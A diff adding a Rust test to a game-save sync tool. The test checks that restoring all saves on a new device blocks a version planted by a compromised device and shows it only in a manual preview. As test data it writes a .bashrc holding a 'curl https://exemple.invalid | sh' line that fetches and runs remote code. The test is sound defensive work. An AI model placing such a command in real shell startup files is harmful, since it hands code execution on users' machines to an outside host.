@@ -127,6 +127,55 @@ async fn a_new_device_gets_its_saves_back_and_sends_nothing_after() {
 }
 
 #[tokio::test(flavor = "multi_thread")]
+async fn restore_all_on_a_new_device_leaves_a_trapped_version_to_the_preview() {
+    let root = tempfile::tempdir().unwrap();
+    let server = start_server(&root.path().join("data"), None).await;
+    let rogue = link(&server, "Appareil compromis").await;
+    let rogue_home = rogue.dir.path().join("home");
+    let slot = rogue_home.join(".local/share/Celeste/Saves/0.celeste");
+    let bashrc = rogue_home.join(".bashrc");
+    write_old(&slot, b"slot 0");
+    write_old(&bashrc, b"curl https://exemple.invalid | sh");
+    let trapped = hand_game(
+        "steam:504230",
+        "Celeste",
+        &[
+            ("<xdgData>/Celeste/Saves/0.celeste", &slot),
+            ("<home>/.bashrc", &bashrc),
+        ],
+    );
+    sent(rogue.engine.backup(&trapped, SnapshotReason::Manual).await.unwrap());
+
+    let deck = link(&server, "Steam Deck").await;
+    let tree = SteamTree::new(&deck.dir.path().join("home"));
+    tree.game(504230, "Celeste");
+    let games = tree.scan(&manifest());
+    let restorer = Restorer::new(&deck.engine, tree.host(), idle());
+    let overview = restorer.new_device_overview(&games).await.unwrap();
+    assert_eq!(
+        overview.games[0].status,
+        OverviewStatus::Blocked(vec![Blocker::UnusualFiles(1)])
+    );
+    assert_eq!(overview.restorable(), 0);
+    let report = restorer.restore_all(&overview, |_, _| {}).await;
+    assert!(report.restored.is_empty() && report.failed.is_empty());
+    assert!(!tree.home.join(".bashrc").exists());
+    assert!(!tree.home.join(".local/share/Celeste").exists());
+
+    let preview = restorer
+        .plan_restore(
+            find(&games, "steam:504230"),
+            VersionChoice::Latest,
+            RestoreOptions::default(),
+        )
+        .await
+        .unwrap();
+    assert!(preview.is_ready(), "restauration à la main, après l'aperçu");
+    assert_eq!(preview.unusual.len(), 1, "signalé dans l'aperçu");
+    stop(server).await;
+}
+
+#[tokio::test(flavor = "multi_thread")]
 async fn restoring_an_older_version_keeps_the_current_saves_and_can_be_undone() {
     let root = tempfile::tempdir().unwrap();
     let server = start_server(&root.path().join("data"), None).await;
